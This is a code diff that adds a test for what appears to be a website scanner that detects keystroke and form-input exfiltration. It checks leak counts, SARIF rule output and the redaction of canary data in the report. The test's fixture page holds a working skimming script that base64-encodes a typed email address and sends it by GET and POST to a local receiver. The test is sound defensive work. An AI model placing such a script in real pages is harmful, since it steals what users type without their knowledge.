@@ -526,6 +526,57 @@ test("Chromium typing counts match receiver logs for refused, sent and repeated 
   }
 });
 
+test("Chromium query and form envelopes agree with the receiver and count each send once", async t => {
+  let port: number;
+  const receipts = new Map<string, string>();
+  const server = http.createServer(async (req, res) => {
+    const url = new URL(req.url!, "http://localhost");
+    if (url.pathname === "/receive") {
+      let body = "";
+      for await (const chunk of req) body += chunk;
+      const data = (req.method === "GET" ? url.searchParams : new URLSearchParams(body)).get("data")!;
+      receipts.set(req.method!, data);
+      res.writeHead(204).end();
+      return;
+    }
+    res.writeHead(200, { "Content-Type": "text/html" });
+    res.end(`<!doctype html><h1>Contact</h1><input type="email"><script>
+      document.querySelector("input").addEventListener("input", ({target}) => {
+        const url = "http://localhost:${port}/receive";
+        const data = btoa(JSON.stringify({ email: target.value }));
+        const params = new URLSearchParams({ version: "1", data, copy: data });
+        fetch(url + "?" + params, { mode: "no-cors" });
+        fetch(url, { mode: "no-cors", method: "POST", body: params });
+      }, { once: true });
+    </script>`);
+  });
+  await new Promise<void>((resolve, reject) => server.once("error", reject).listen(0, "127.0.0.1", resolve));
+  port = (server.address() as { port: number }).port;
+  t.after(async () => {
+    await closeSharedBrowserV3();
+    server.closeAllConnections();
+    await new Promise<void>(resolve => server.close(() => resolve()));
+  });
+  const report = await scanSiteV3(
+    { url: `http://127.0.0.1:${port}/`, scrollCheck: false, activeInputProbe: true, policyCheck: false },
+    { allowLoopbackFixture: true, passiveDwellMs: 400, inputDwellMs: 600, resolveCnameChain: async () => ({ chain: [], terminated: true }) }
+  );
+  const data = receipts.get("GET");
+  assert.ok(data);
+  assert.equal(receipts.get("POST"), data);
+  assert.match(JSON.parse(Buffer.from(data, "base64").toString()).email, /^sblcanary[0-9a-f]+@example\.invalid$/);
+  const arm = report.leadArm;
+  assert.equal(arm.keystrokes.fieldsTyped, 1);
+  assert.equal(arm.probes.keystrokes.status, "complete");
+  assert.deepEqual(arm.keystrokes.leaks.map(l => l.transport).sort(), ["http-body", "http-url"]);
+  assert.equal(arm.summary.keystrokeLeaksCount, 2);
+  assert.equal(evaluateFailOnRulesV3(report, null, ["keystrokes"])[0].kind, "policy-violation");
+  const sarif = reportToSarifV3(report);
+  assert.equal(sarif.runs[0].results.filter(r => r.ruleId === "SBL-KEYSTROKE-EXFIL").length, 2);
+  const exported = JSON.stringify([report, sarif]);
+  assert.ok(!exported.includes("sblcanary") && !exported.includes(data.replace(/=+$/, "")));
+});
+
 test("delivered typing envelopes at the capture limit and unreadable sends to unresolved aliases cannot pass", async t => {
   let port: number;
   const receipts: { size: number; typed: boolean }[] = [];
